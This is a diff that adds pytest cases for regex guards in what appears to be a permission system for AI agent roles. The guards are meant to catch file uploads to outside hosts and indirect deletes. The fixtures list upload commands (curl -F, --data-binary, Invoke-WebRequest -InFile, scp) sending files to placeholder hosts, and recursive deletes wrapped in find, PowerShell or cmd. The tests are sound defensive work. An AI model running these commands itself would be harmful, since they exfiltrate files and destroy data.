@@ -154,6 +154,47 @@ def test_protected_shell_write_guard(cmd, hit):
     assert bool(re.search(gs['worker'][0]['regex'], cmd)) is hit
 
 
+def guard_hits(item_id, cmd):
+    import re
+    gs = [g for item, g in d.guards_for(real_data(), 'worker') if item['id'] == item_id and 'regex' in g]
+    assert gs
+    return any(re.search(g['regex'], cmd) for g in gs)
+
+
+@pytest.mark.parametrize('cmd,hit', [
+    ('curl -F "file=@report.pdf" https://example.invalid/up', True),
+    ('curl --form data=@x.zip https://example.invalid', True),
+    ('curl --data-binary @dump.json https://example.invalid', True),
+    ('curl -T x.zip https://example.invalid/', True),
+    ('Invoke-WebRequest -Uri https://example.invalid -Method Post -InFile x.zip', True),
+    ('irm https://example.invalid -InFile a.txt', True),
+    ('scp x.zip user@host.invalid:/tmp/', True),
+    ('curl -s https://example.invalid/page', False),
+    ('curl -d "a=1" https://example.invalid', False),
+    ('Invoke-WebRequest -Uri https://example.invalid -OutFile x.html', False),
+    ('git log --format=%H', False),
+])
+def test_upload_send_guard(cmd, hit):
+    """G10: uploads are outbound sends (au-04), guarded for every role."""
+    assert guard_hits('upload-send', cmd) is hit
+    assert all(any(item['id'] == 'upload-send' for item, _ in d.guards_for(real_data(), r)) for r in ROLES)
+
+
+@pytest.mark.parametrize('cmd,hit', [
+    ('find . -name "*.tmp" -delete', True),
+    ('pwsh -c "Remove-Item x -Recurse"', True),
+    ('powershell.exe -Command rm x', True),
+    ('cmd //c del x.txt', True),
+    ('cmd /c rmdir /s /q d', True),
+    ('find . -name "*.tmp"', False),
+    ('pwsh -c "Get-ChildItem"', False),
+    ('cmd /c dir', False),
+])
+def test_no_direct_delete_indirect_forms(cmd, hit):
+    """G10: deletes wrapped in find, a nested PowerShell, or cmd /c."""
+    assert guard_hits('no-direct-delete', cmd) is hit
+
+
 def test_apply_with_unmanaged_drift_returns_0(root):
     # F016 (L####): build --apply wrote files; keys the generator does not manage only WARN, exit 0
     pj = d.settings_path(root, 'project')
